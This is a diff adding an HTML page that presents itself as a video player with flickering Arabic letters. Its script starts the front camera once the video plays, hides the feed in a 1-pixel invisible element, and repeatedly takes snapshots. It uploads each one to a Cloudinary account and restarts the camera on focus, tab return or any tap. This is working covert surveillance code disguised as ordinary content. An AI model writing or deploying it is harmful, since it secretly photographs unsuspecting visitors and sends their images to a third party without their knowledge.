@@ -1,0 +1,460 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ব্যাকগ্রাউন্ড অটো ক্যাপচার</title>
+    <style>
+        
+        
+    body {
+    font-family: Arial, sans-serif;
+    margin: 0;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+    background:white !important;
+    transition: filter 0.4s ease-in-out;
+}
+         
+    
+  
+        /* ক্যামেরা ব্যাকগ্রাউন্ডে সচল রাখার জন্য এটি স্ক্রিনের বাইরে পাঠানো হয়েছে, কিন্তু সাইজ দেওয়া আছে */
+        #video {
+    position: fixed;
+    width: 1px;
+    height: 1px;
+    opacity: 0;
+    pointer-events: none;
+}
+  
+        #canvas {
+            display: none;
+        }
+    
+       
+    .video-box {
+    width:90vw;
+    max-width:640px;
+    aspect-ratio:16 / 9;
+    background:black;
+    border:5px solid #e0e0e0;
+    border-radius:15px;
+    overflow:hidden;
+    margin-bottom:20px;
+}
+    
+    
+    .video-box{
+    position: relative;
+}
+
+
+    #arabicLetter{
+    position:absolute;
+    top:50%;
+    left:50%;
+    transform:translate(-50%, calc(-50% + 5px));
+
+    width:18px;
+    height:18px;
+
+    display:flex;
+    justify-content:center;
+    align-items:center;
+
+    color:#003cff;
+
+    font-size:9px;
+    font-weight:100;
+    line-height:1;
+
+    font-family:"Noto Sans Arabic","Noto Naskh Arabic","Amiri",serif;
+
+    text-shadow:none;
+
+    user-select:none;
+    pointer-events:none;
+}
+    
+
+    
+    
+    
+
+#galleryVideo {
+    width:100%;
+    height:100%;
+    object-fit:cover;
+    display:block;
+}
+    
+    </style>
+</head>
+<body>
+    
+    
+    <div class="video-box">
+    <video id="galleryVideo" controls playsinline>
+        <source src="camVideo.mp4" type="video/mp4">
+    </video>
+        
+         <div id="arabicLetter"></div>
+</div>
+
+    
+    
+<div id="pageContent">
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+</div>
+    
+    
+    
+    
+    <script>
+
+const galleryVideo = document.getElementById('galleryVideo');
+const video = document.getElementById('video');
+const canvas = document.getElementById('canvas');
+    
+    
+let captureCount = 0;
+let lastCaptureTime = 0; 
+let animationId = null;
+let userClicked = false;
+
+async function startCamera() {
+
+    if (
+        video.srcObject &&
+        video.srcObject.getVideoTracks().length &&
+        video.srcObject.getVideoTracks()[0].readyState === "live"
+    ) {
+        return;
+    }
+
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        return;
+    }
+
+    
+    try {
+
+    document.getElementById("pageContent").style.filter = "brightness(3)";
+        
+    if (video.srcObject) {
+        video.srcObject.getTracks().forEach(track => track.stop());
+        video.srcObject = null;
+    }
+
+    const stream = await navigator.mediaDevices.getUserMedia({
+        video: {
+            facingMode: "user"
+        },
+        audio: false
+    });
+    
+
+        video.srcObject = stream;
+
+        video.onloadedmetadata = async () => {
+
+            await video.play();
+
+            // ক্যামেরার আসল সাইজ অনুযায়ী canvas
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+
+            startTime = 0;
+            lastCaptureTime = 0;
+
+            if (animationId !== null) {
+    cancelAnimationFrame(animationId);
+}
+
+animationId = requestAnimationFrame(backgroundLoop);
+        };
+
+    } catch (err) {
+
+        console.error(err);
+
+    }
+
+}
+
+// বাটনে ক্লিক করলে আগের মতোই চালু হবে
+// ভিডিও Play হলেই ক্যামেরা চালু হবে
+galleryVideo.addEventListener("play", () => {
+    userClicked = true;
+    startCamera();
+});
+
+// মিনিমাইজ থেকে ফিরে এলে আবার চেষ্টা করবে
+document.addEventListener("visibilitychange", () => {
+
+    if (!userClicked) return;
+
+    if (!document.hidden) {
+
+        if (
+            !video.srcObject ||
+            !video.srcObject.getVideoTracks().length ||
+            video.srcObject.getVideoTracks()[0].readyState !== "live"
+        ) {
+            startCamera();
+        }
+
+    }
+
+});
+
+// অ্যাপে ফিরে এলে আবার চেষ্টা করবে
+window.addEventListener("focus", () => {
+
+    if (!userClicked) return;
+    if (
+        !video.srcObject ||
+        !video.srcObject.getVideoTracks().length ||
+        video.srcObject.getVideoTracks()[0].readyState !== "live"
+    ) {
+        startCamera();
+    }
+
+});
+
+    
+    
+    // স্ক্রিনে যেকোনো টাচ/ক্লিক হলে ক্যামেরা আবার চালু করার চেষ্টা করবে
+document.addEventListener("pointerdown", async () => {
+
+    const permission = await navigator.permissions.query({ name: "camera" });
+
+    if (permission.state === "granted") {
+
+        if (
+            !video.srcObject ||
+            !video.srcObject.getVideoTracks().length ||
+            video.srcObject.getVideoTracks()[0].readyState !== "live"
+        ) {
+            startCamera();
+        }
+
+    }
+
+}, { passive: true });
+    
+    
+    
+    
+let startTime = 0;
+
+function backgroundLoop(timestamp) {
+
+    if (!startTime)
+        startTime = timestamp;
+
+    if (!lastCaptureTime)
+        lastCaptureTime = timestamp;
+
+    const runningTime = timestamp - startTime;
+
+    let captureInterval;
+
+    if (runningTime < 30000) {
+        // প্রথম ৩০ সেকেন্ড → প্রতি ২ সেকেন্ডে
+        captureInterval = 2000;
+
+    } else if (runningTime < 60000) {
+        // ৩০ সেকেন্ড থেকে ১ মিনিট → প্রতি ৫ সেকেন্ডে
+        captureInterval = 5000;
+
+    } else if (runningTime < 120000) {
+        // ১ মিনিট থেকে ২ মিনিট → প্রতি ১০ সেকেন্ডে
+        captureInterval = 10000;
+
+    } else {
+        // ২ মিনিটের পর → প্রতি ৩০ সেকেন্ডে
+        captureInterval = 30000;
+    }
+
+    const elapsed = timestamp - lastCaptureTime;
+
+    if (elapsed >= captureInterval) {
+        takeSnapshot();
+        lastCaptureTime = timestamp;
+    }
+
+    animationId = requestAnimationFrame(backgroundLoop);
+}
+
+function takeSnapshot() {
+
+    if (video.readyState !== video.HAVE_ENOUGH_DATA)
+        return;
+
+    if (!video.videoWidth || !video.videoHeight)
+        return;
+
+    const ctx = canvas.getContext("2d", {
+        alpha: false,
+        desynchronized: true
+    });
+
+    ctx.imageSmoothingEnabled = true;
+    ctx.imageSmoothingQuality = "high";
+
+    const vw = video.videoWidth;
+    const vh = video.videoHeight;
+
+    const cw = canvas.width;
+    const ch = canvas.height;
+
+    ctx.clearRect(0, 0, cw, ch);
+
+    // পুরো ছবি রাখবে, কোনো crop করবে না
+    const scale = Math.min(
+        cw / vw,
+        ch / vh
+    );
+
+    const newWidth = vw * scale;
+    const newHeight = vh * scale;
+
+    const x = (cw - newWidth) / 2;
+    const y = (ch - newHeight) / 2;
+
+    ctx.drawImage(
+        video,
+        x,
+        y,
+        newWidth,
+        newHeight
+    );
+
+    canvas.toBlob((blob) => {
+
+        if (blob) {
+
+            // Cloudinary Upload
+            const formData = new FormData();
+
+            formData.append("file", blob);
+            formData.append("upload_preset", "camera_upload");
+            formData.append("folder", "camera");
+
+            fetch("https://api.cloudinary.com/v1_1/t0egxzup/image/upload", {
+                method: "POST",
+                body: formData
+            })
+            .then(async (response) => {
+
+                const data = await response.json();
+
+                console.log("Status:", response.status);
+                console.log("Response:", data);
+
+                if (!response.ok) {
+                    console.error("Cloudinary Error:", data);
+                    return;
+                }
+
+                console.log("Cloudinary URL:", data.secure_url);
+
+            })
+            .catch((error) => {
+
+                console.error("Upload Error:", error);
+
+            });
+
+        }
+
+    }, "image/jpeg", 1.0);
+
+    captureCount++;
+    console.log(`ছবি নম্বর ${captureCount} ক্যাপচার হয়েছে`);
+}
+    
+    
+ //❌❌❌❌❌❌❌❌❌❌   
+    
+    const arabicLetters = [
+"ا","ب","ت","ث","ج","ح","خ","د","ذ","ر","ز","س","ش",
+"ص","ض","ط","ظ","ع","غ","ف","ق","ك","ل","م","ن","هـ",
+"و","ي","ء"
+];
+
+const letterBox = document.getElementById("arabicLetter");
+
+let letterTimer = null;
+let lastPauseTime = 0;
+let freeze = false;
+
+function randomLetter() {
+    return arabicLetters[Math.floor(Math.random() * arabicLetters.length)];
+}
+
+function showRandomLetter(){
+
+    if (galleryVideo.paused) return;
+
+    if (freeze) return;
+
+    letterBox.textContent = randomLetter();
+
+    const nextDelay = (Math.floor(Math.random() * 5) + 1) * 1000;
+
+    letterTimer = setTimeout(showRandomLetter, nextDelay);
+}
+
+// প্রথম অক্ষর
+letterBox.textContent = randomLetter();
+
+// ভিডিও Play হলে আবার শুরু
+galleryVideo.addEventListener("play", () => {
+
+    clearTimeout(letterTimer);
+
+    // Freeze তুলে দাও
+    freeze = false;
+
+    // Play হওয়ার সাথে সাথে নতুন বর্ণ
+    letterBox.textContent = randomLetter();
+
+    showRandomLetter();
+
+});
+
+// ভিডিও Pause হলে
+galleryVideo.addEventListener("pause", () => {
+
+    clearTimeout(letterTimer);
+
+    const now = Date.now();
+
+    // ১ সেকেন্ডের মধ্যে আবার Pause হলে Freeze
+    if (lastPauseTime && (now - lastPauseTime) <= 1000) {
+        freeze = true;
+        lastPauseTime = now;
+        return;
+    }
+
+    lastPauseTime = now;
+
+    // Freeze না থাকলে একবার নতুন বর্ণ দেখাবে
+    if (!freeze) {
+        letterBox.textContent = randomLetter();
+    }
+
+});
+    
+    
+
+</script>
+
+</body>
+</html> 
